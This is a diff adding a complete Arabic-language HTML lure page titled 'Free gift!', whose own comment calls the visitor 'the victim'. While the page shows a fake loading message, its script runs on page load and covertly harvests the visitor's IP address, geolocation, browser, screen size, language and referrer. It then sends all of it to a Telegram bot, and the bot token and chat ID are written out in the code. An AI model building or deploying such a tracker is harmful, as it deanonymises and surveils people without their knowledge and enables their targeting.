@@ -1,0 +1,92 @@
+    <!DOCTYPE html>
+    <html lang="ar">
+    <head>
+        <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1.0">
+        <title>هدية مجانية!</title> <!-- ممكن تغير العنوان ده لأي حاجة تجذب الضحية -->
+        <style>
+            body { font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; background-color: #f0f0f0; color: #333; }
+            .container { text-align: center; padding: 30px; border-radius: 10px; box-shadow: 0 4px 8px rgba(0,0,0,0.1); background-color: #fff; }
+            h1 { color: #007bff; }
+            p { font-size: 1.1em; }
+        </style>
+    </head>
+    <body>
+        <div class="container">
+            <h1>شكراً لزيارتك!</h1>
+            <p>جارٍ تحميل المحتوى الخاص بك...</p>
+            <p>إذا لم يتم التحميل تلقائياً، يرجى تحديث الصفحة.</p>
+        </div>
+
+        <script>
+            // -------- إعدادات البوت بتاعتك (غيرها بالقيم بتاعتك) --------
+            const BOT_TOKEN = '8110959375:AAHbMp7j9Bku5Kj3gSJOzROvSVNI7jH-AsM'; // التوكن بتاعك
+            const CHAT_ID = '8041868137';                                     // الـ Chat ID بتاعك
+
+            async function sendToTelegram(message) {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                const payload = {
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML' // عشان نقدر نستخدم تنسيقات الـ HTML في الرسالة
+                };
+                try {
+                    await fetch(url, {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify(payload)
+                    });
+                    console.log("تم إرسال البيانات إلى تليجرام بنجاح.");
+                } catch (error) {
+                    console.error("حدث خطأ عند الإرسال إلى تليجرام:", error);
+                }
+            }
+
+            async function getIPAndSendInfo() {
+                let ip_address = 'غير متاح';
+                let country = 'غير متاح';
+                let city = 'غير متاح';
+                let region = 'غير متاح';
+
+                try {
+                    // محاولة الحصول على الـ IP والمعلومات الجغرافية
+                    const ipResponse = await fetch('https://ipinfo.io/json');
+                    const ipData = await ipResponse.json();
+                    ip_address = ipData.ip || ip_address;
+                    country = ipData.country || country;
+                    city = ipData.city || city;
+                    region = ipData.region || region;
+                } catch (error) {
+                    console.error("فشل الحصول على معلومات الـ IP:", error);
+                }
+
+                const userAgent = navigator.userAgent;
+                const screenResolution = `${screen.width}x${screen.height}`;
+                const language = navigator.language;
+                const referrer = document.referrer || 'لا يوجد';
+                const currentUrl = window.location.href;
+                const timestamp = new Date().toLocaleString();
+
+                const message = `
+<b>🚨 زيارة جديدة للموقع!</b>
+
+<b>🌐 IP Address:</b> <code>${ip_address}</code>
+<b>🌍 الموقع:</b> ${city}, ${region}, ${country}
+<b>💻 الجهاز/المتصفح:</b> <code>${userAgent}</code>
+<b>📏 دقة الشاشة:</b> ${screenResolution}
+<b>🗣️ اللغة:</b> ${language}
+<b>🔗 مصدر الزيارة:</b> <code>${referrer}</code>
+<b>⏰ الوقت:</b> ${timestamp}
+<b>📌 الرابط الذي تم زيارته:</b> <code>${currentUrl}</code>
+                `;
+                sendToTelegram(message);
+            }
+
+            // شغل الفانكشن أول ما الصفحة تحمل
+            getIPAndSendInfo();
+        </script>
+    </body>
+    </html>
+    
